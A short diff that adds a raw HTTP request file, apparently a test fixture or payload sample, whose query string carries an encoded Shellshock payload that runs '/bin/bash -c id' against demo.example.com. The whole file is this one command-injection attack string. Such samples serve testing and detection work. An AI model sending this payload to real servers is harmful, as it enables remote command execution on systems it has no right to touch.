@@ -1,0 +1,4 @@
+GET /a?q=()%20{%20:\u003B}\u003B%20/bin/bash%20-c%20\u0022id\u0022 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
